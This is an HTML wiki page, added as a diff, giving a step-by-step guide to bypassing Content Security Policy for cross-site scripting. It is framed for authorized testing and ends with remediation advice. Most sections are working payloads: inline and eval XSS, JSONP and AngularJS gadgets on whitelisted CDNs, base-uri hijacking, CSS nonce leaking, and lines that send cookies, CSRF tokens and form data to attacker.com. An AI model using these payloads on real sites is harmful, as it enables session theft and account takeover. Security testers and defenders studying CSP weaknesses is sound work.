@@ -1,0 +1,298 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Performing Content Security Policy Bypass | risks.dev</title>
+<meta name="description" content="Analyze Content-Security-Policy headers and bypass them to achieve cross-site scripting by exploiting unsafe-inline/unsafe-eval, whitelisted JSONP...">
+<link rel="canonical" href="https://risks.dev/wiki/guides/performing-content-security-policy-bypass">
+<meta property="og:title" content="Performing Content Security Policy Bypass | risks.dev">
+<meta property="og:description" content="Analyze Content-Security-Policy headers and bypass them to achieve cross-site scripting by exploiting unsafe-inline/unsafe-eval, whitelisted JSONP...">
+<meta property="og:url" content="https://risks.dev/wiki/guides/performing-content-security-policy-bypass">
+<meta property="og:type" content="website">
+<meta name="agent:instructions" content="Use this search API to find security guides on this site with keywords, instead of crawling individual pages. Results are returned in Markdown.">
+<meta name="agent:endpoint" content="https://risks.dev/.well-known/search?q={query}">
+<meta name="agent:method" content="GET">
+<meta name="agent:documentation" content="https://developers.cloudflare.com/ai-search/how-to/search-for-agents/">
+<link rel="icon" href="/favicon.svg" type="image/svg+xml">
+<link rel="stylesheet" href="/site.css">
+<script src="/webmcp.js" defer></script>
+</head>
+<body>
+<a class="skip" href="#main">Skip to content</a>
+<header class="top wrap">
+  <a class="brand" href="/"><img src="/favicon.svg" alt="" width="28" height="28">risks.dev</a>
+  <nav aria-label="Main"><a href="/#connect">Connect</a><a href="/wiki">Wiki</a><a href="/support">Support</a></nav>
+</header>
+<main id="main">
+<article class="wrap prose wiki">
+<nav class="crumbs" aria-label="Breadcrumb"><a href="/wiki">Wiki</a> <span aria-hidden="true">/</span> <a href="/wiki/guides">Guides</a> <span aria-hidden="true">/</span> <a href="/wiki/subjects/web-application-security">Web application security</a></nav>
+<h1>Performing Content Security Policy Bypass</h1>
+<p class="lead">Analyze Content-Security-Policy headers and bypass them to achieve cross-site scripting by exploiting unsafe-inline/unsafe-eval, whitelisted JSONP endpoints, base-uri and form-action gaps, and nonce/hash weaknesses, then exfiltrate data even without script-src control. Use during web application security assessments or bug bounty hunting when XSS is found but blocked by CSP, or when auditing CSP header configuration for weaknesses.</p>
+<p class="notice"><strong>Authorized testing only.</strong> This guide covers attack or security testing techniques. Use it only on systems you own or have written permission to test.</p>
+<details class="toc"><summary>On this page</summary><ul><li><a href="#s-when-to-use">When to Use</a></li><li><a href="#s-prerequisites">Prerequisites</a></li><li><a href="#s-workflow">Workflow</a></li><li><a href="#s-key-concepts">Key Concepts</a></li><li><a href="#s-tools-systems">Tools &amp; Systems</a></li><li><a href="#s-common-scenarios">Common Scenarios</a></li><li><a href="#s-output-format">Output Format</a></li></ul></details>
+<h2 id="s-when-to-use">When to Use</h2>
+<ul>
+<li>When XSS is found but execution is blocked by Content Security Policy</li>
+<li>During web application security assessments to evaluate CSP effectiveness</li>
+<li>When testing the robustness of CSP against known bypass techniques</li>
+<li>During bug bounty hunting where CSP prevents direct XSS exploitation</li>
+<li>When auditing CSP header configuration for security weaknesses</li>
+</ul>
+<h2 id="s-prerequisites">Prerequisites</h2>
+<ul>
+<li>Burp Suite for intercepting responses and analyzing CSP headers</li>
+<li>CSP Evaluator (Google) for automated policy analysis</li>
+<li>Understanding of CSP directives (script-src, default-src, style-src, etc.)</li>
+<li>Knowledge of CSP bypass techniques (JSONP, base-uri, object-src)</li>
+<li>Browser developer tools for CSP violation monitoring</li>
+<li>Collection of whitelisted domain JSONP endpoints</li>
+</ul>
+<h2 id="s-workflow">Workflow</h2>
+<h3 id="s-step-1-analyze-the-csp-policy">Step 1 — Analyze the CSP Policy</h3>
+<pre tabindex="0"><code># Extract CSP from response headers
+curl -sI http://target.com | grep -i &quot;content-security-policy&quot;
+
+# Check for CSP in meta tags
+curl -s http://target.com | grep -i &quot;content-security-policy&quot;
+
+# Analyze CSP with Google CSP Evaluator
+# Visit: https://csp-evaluator.withgoogle.com/
+# Paste the CSP policy for automated analysis
+
+# Check for report-only mode (not enforced)
+curl -sI http://target.com | grep -i &quot;content-security-policy-report-only&quot;
+# If only report-only exists, CSP is NOT enforced - XSS works directly
+
+# Parse directive values
+# Example CSP:
+# script-src 'self' 'unsafe-inline' https://cdn.example.com;
+# default-src 'self'; style-src 'self' 'unsafe-inline';
+# img-src *; connect-src 'self'</code></pre>
+<h3 id="s-step-2-exploit-unsafe-inline-and-unsafe-eval">Step 2 — Exploit unsafe-inline and unsafe-eval</h3>
+<pre tabindex="0"><code># If script-src includes 'unsafe-inline':
+# CSP is effectively bypassed for inline scripts
+&lt;script&gt;alert(document.domain)&lt;/script&gt;
+&lt;img src=x onerror=&quot;alert(1)&quot;&gt;
+
+# If script-src includes 'unsafe-eval':
+# eval() and related functions work
+&lt;script&gt;eval('alert(1)')&lt;/script&gt;
+&lt;script&gt;setTimeout('alert(1)',0)&lt;/script&gt;
+&lt;script&gt;new Function('alert(1)')()&lt;/script&gt;
+
+# If 'unsafe-inline' with nonce:
+# unsafe-inline is ignored when nonce is present (CSP3)
+# Focus on nonce leaking instead</code></pre>
+<h3 id="s-step-3-exploit-whitelisted-domain-jsonp-endpoints">Step 3 — Exploit Whitelisted Domain JSONP Endpoints</h3>
+<pre tabindex="0"><code># If CSP whitelists a domain with JSONP endpoints:
+# script-src 'self' https://accounts.google.com
+
+# Find JSONP endpoints on whitelisted domains
+# Google:
+&lt;script src=&quot;https://accounts.google.com/o/oauth2/revoke?callback=alert(1)&quot;&gt;&lt;/script&gt;
+
+# Common JSONP endpoints:
+# https://www.google.com/complete/search?client=chrome&amp;q=test&amp;callback=alert(1)//
+# https://cdnjs.cloudflare.com/ajax/libs/angular.js/1.6.0/angular.min.js
+
+# If AngularJS is whitelisted (CDN):
+# script-src includes cdnjs.cloudflare.com or ajax.googleapis.com
+&lt;script src=&quot;https://cdnjs.cloudflare.com/ajax/libs/angular.js/1.6.0/angular.min.js&quot;&gt;&lt;/script&gt;
+&lt;div ng-app ng-csp&gt;{{$eval.constructor('alert(1)')()}}&lt;/div&gt;
+
+# Exploit JSONP on whitelisted APIs
+&lt;script src=&quot;https://whitelisted-api.com/endpoint?callback=alert(1)//&quot;&gt;
+&lt;/script&gt;</code></pre>
+<h3 id="s-step-4-exploit-base-uri-and-form-action-bypasses">Step 4 — Exploit base-uri and Form Action Bypasses</h3>
+<pre tabindex="0"><code># If base-uri is not restricted:
+# Inject &lt;base&gt; tag to redirect relative script loads
+&lt;base href=&quot;https://attacker.com/&quot;&gt;
+# All relative script src will load from attacker.com
+
+# If form-action is not restricted:
+# Steal data via form submission
+&lt;form action=&quot;https://attacker.com/steal&quot; method=&quot;POST&quot;&gt;
+  &lt;input name=&quot;csrf_token&quot; value=&quot;&quot;&gt;
+&lt;/form&gt;
+&lt;script&gt;document.forms[0].submit()&lt;/script&gt;
+
+# If object-src is not restricted:
+# Use Flash or plugin-based XSS
+&lt;object data=&quot;https://attacker.com/exploit.swf&quot;&gt;&lt;/object&gt;
+&lt;embed src=&quot;https://attacker.com/exploit.swf&quot;&gt;</code></pre>
+<h3 id="s-step-5-exploit-nonce-and-hash-bypasses">Step 5 — Exploit Nonce and Hash Bypasses</h3>
+<pre tabindex="0"><code># Nonce leaking via CSS attribute selectors
+# If attacker can inject HTML (but not script due to CSP nonce):
+&lt;style&gt;
+  script[nonce^=&quot;a&quot;] { background: url(&quot;https://attacker.com/leak?nonce=a&quot;); }
+  script[nonce^=&quot;b&quot;] { background: url(&quot;https://attacker.com/leak?nonce=b&quot;); }
+&lt;/style&gt;
+# Brute-force each character position to leak the nonce
+
+# Nonce reuse detection
+# If the same nonce is used across multiple pages or requests:
+# Capture nonce from one page, use it to inject script on another
+
+# DOM clobbering to override nonce checking
+&lt;form id=&quot;csp&quot;&gt;&lt;input name=&quot;nonce&quot; value=&quot;attacker-controlled&quot;&gt;&lt;/form&gt;
+
+# Script gadgets in whitelisted libraries
+# If a whitelisted JS library has a gadget that creates scripts:
+# jQuery: $.getScript(), $.globalEval()
+# Lodash: _.template()
+# DOMPurify bypass via prototype pollution
+
+# Policy injection via reflected parameters
+# If CSP header reflects user input:
+# Inject: ;script-src 'unsafe-inline'
+# Or inject: ;report-uri /csp-report;script-src-elem 'unsafe-inline'</code></pre>
+<h3 id="s-step-6-exploit-data-exfiltration-without-script-src">Step 6 — Exploit Data Exfiltration Without script-src</h3>
+<pre tabindex="0"><code># Even without script execution, data exfiltration is possible:
+
+# Via img-src (if allows external):
+&lt;img src=&quot;https://attacker.com/steal?data=SENSITIVE_DATA&quot;&gt;
+
+# Via CSS injection (if style-src allows unsafe-inline):
+&lt;style&gt;
+input[value^=&quot;a&quot;] { background: url(&quot;https://attacker.com/?char=a&quot;); }
+input[value^=&quot;b&quot;] { background: url(&quot;https://attacker.com/?char=b&quot;); }
+&lt;/style&gt;
+
+# Via connect-src (if allows external):
+&lt;script nonce=&quot;valid&quot;&gt;
+  fetch('https://attacker.com/steal?data=' + document.cookie);
+&lt;/script&gt;
+
+# Via DNS prefetch:
+&lt;link rel=&quot;dns-prefetch&quot; href=&quot;//data.attacker.com&quot;&gt;
+
+# Via WebRTC (if not blocked):
+# WebRTC can leak data through STUN/TURN servers</code></pre>
+<h2 id="s-key-concepts">Key Concepts</h2>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>Concept</th>
+<th>Description</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>unsafe-inline</td>
+<td>CSP directive allowing inline script execution, defeating XSS protection</td>
+</tr>
+<tr>
+<td>Nonce-based CSP</td>
+<td>Using random nonces to allow specific scripts while blocking injected ones</td>
+</tr>
+<tr>
+<td>JSONP Bypass</td>
+<td>Exploiting JSONP endpoints on whitelisted domains to execute attacker callbacks</td>
+</tr>
+<tr>
+<td>Policy Injection</td>
+<td>Injecting CSP directives through reflected user input in headers</td>
+</tr>
+<tr>
+<td>base-uri Hijacking</td>
+<td>Redirecting relative script loads by injecting a base element</td>
+</tr>
+<tr>
+<td>Script Gadgets</td>
+<td>Legitimate library features that can be abused to bypass CSP</td>
+</tr>
+<tr>
+<td>CSP Report-Only</td>
+<td>Non-enforcing CSP mode that only logs violations without blocking</td>
+</tr>
+</tbody></table></div>
+<h2 id="s-tools-systems">Tools &amp; Systems</h2>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>Tool</th>
+<th>Purpose</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>CSP Evaluator</td>
+<td>Google tool for analyzing CSP policy weaknesses</td>
+</tr>
+<tr>
+<td>Burp Suite</td>
+<td>HTTP proxy for CSP header analysis and bypass testing</td>
+</tr>
+<tr>
+<td>CSP Scanner</td>
+<td>Browser extension for identifying CSP bypass opportunities</td>
+</tr>
+<tr>
+<td>csp-bypass</td>
+<td>Curated list of CSP bypass techniques and payloads</td>
+</tr>
+<tr>
+<td>RetireJS</td>
+<td>Identify vulnerable JavaScript libraries on whitelisted CDNs</td>
+</tr>
+<tr>
+<td>DOM Invader</td>
+<td>Burp tool for testing CSP bypasses through DOM manipulation</td>
+</tr>
+</tbody></table></div>
+<h2 id="s-common-scenarios">Common Scenarios</h2>
+<ol>
+<li><strong>JSONP Callback XSS</strong> — Exploit JSONP endpoints on whitelisted CDN domains to execute JavaScript callbacks containing XSS payloads</li>
+<li><strong>AngularJS Sandbox Escape</strong> — Load AngularJS from whitelisted CDN and use template injection to bypass CSP script restrictions</li>
+<li><strong>Nonce Leakage</strong> — Extract CSP nonce values through CSS injection or DOM clobbering to inject scripts with valid nonces</li>
+<li><strong>Base URI Hijacking</strong> — Inject base element to redirect all relative script loads to attacker-controlled server</li>
+<li><strong>Report-Only Exploitation</strong> — Identify CSP in report-only mode where violations are logged but not blocked, enabling direct XSS</li>
+</ol>
+<h2 id="s-output-format">Output Format</h2>
+<pre tabindex="0"><code>## CSP Bypass Assessment Report
+- **Target**: http://target.com
+- **CSP Mode**: Enforced
+- **Policy**: script-src 'self' https://cdn.jsdelivr.net; default-src 'self'
+
+### CSP Analysis
+| Directive | Value | Risk |
+|-----------|-------|------|
+| script-src | 'self' cdn.jsdelivr.net | JSONP/Library bypass possible |
+| default-src | 'self' | Moderate |
+| base-uri | Not set | base-uri hijacking possible |
+| object-src | Not set (falls back to default-src) | Low |
+
+### Bypass Techniques Found
+| # | Technique | Payload | Impact |
+|---|-----------|---------|--------|
+| 1 | AngularJS via CDN | Load angular.min.js + template injection | Full XSS |
+| 2 | Missing base-uri | &lt;base href=&quot;https://evil.com/&quot;&gt; | Script hijack |
+
+### Remediation
+- Remove whitelisted CDN domains; use nonce-based or hash-based CSP
+- Add base-uri 'self' to prevent base element injection
+- Add object-src 'none' to block plugin-based execution
+- Migrate from unsafe-inline to strict nonce-based policy
+- Implement strict-dynamic for modern CSP3 browsers</code></pre>
+
+<h2 id="about-this-guide">About this guide</h2>
+<ul>
+<li>Subject: <a href="/wiki/subjects/web-application-security">Web application security</a></li>
+<li>Name to use with <a href="/wiki/mcp-tools#get_skill">get_skill</a>: <code>performing-content-security-policy-bypass</code></li>
+<li>MITRE ATT&amp;CK: T1190, T1059.007, T1505.003, T1083, T1055</li>
+<li>NIST CSF: PR.PS-01, ID.RA-01, PR.DS-10, DE.CM-01</li>
+<li>Tools: <a href="/wiki/security-tools#t-csp-evaluator">CSP Evaluator</a>, <a href="/wiki/security-tools#t-burp-suite">Burp Suite</a>, <a href="/wiki/security-tools#t-csp-scanner">CSP Scanner</a>, <a href="/wiki/security-tools#t-csp-bypass">csp-bypass</a>, <a href="/wiki/security-tools#t-retirejs">RetireJS</a>, <a href="/wiki/security-tools#t-dom-invader">DOM Invader</a></li>
+<li><a href="/skills/performing-content-security-policy-bypass/SKILL.md">Markdown file</a></li>
+</ul>
+<p>From <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, <a href="/LICENSE.txt">Apache 2.0</a>. It can be wrong or out of date, so review commands before running them.</p>
+<h2 id="related-guides">Related guides</h2>
+<ul><li><a href="/wiki/guides/exploiting-prototype-pollution-in-javascript">Exploiting Prototype Pollution in JavaScript</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/performing-web-application-firewall-bypass">Performing Web Application Firewall Bypass</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/testing-for-xss-vulnerabilities-with-burpsuite">Testing for XSS Vulnerabilities with Burp Suite</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/implementing-runtime-application-self-protection">Implementing Runtime Application Self-Protection</a></li><li><a href="/wiki/guides/testing-for-xss-vulnerabilities">Testing for XSS Vulnerabilities</a> <span class="badge">Authorized testing</span></li></ul>
+</article>
+</main>
+<footer>
+  <div class="wrap">
+    <p>Skill guides: <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, used under the <a href="/LICENSE.txt">Apache 2.0 license</a>. risks.dev is an independent project and isn't affiliated with Anthropic.</p>
+    <nav aria-label="Footer"><a href="/support">Support</a><a href="/privacy">Privacy</a><a href="/llms.txt">llms.txt</a></nav>
+  </div>
+</footer>
+</body>
+</html>
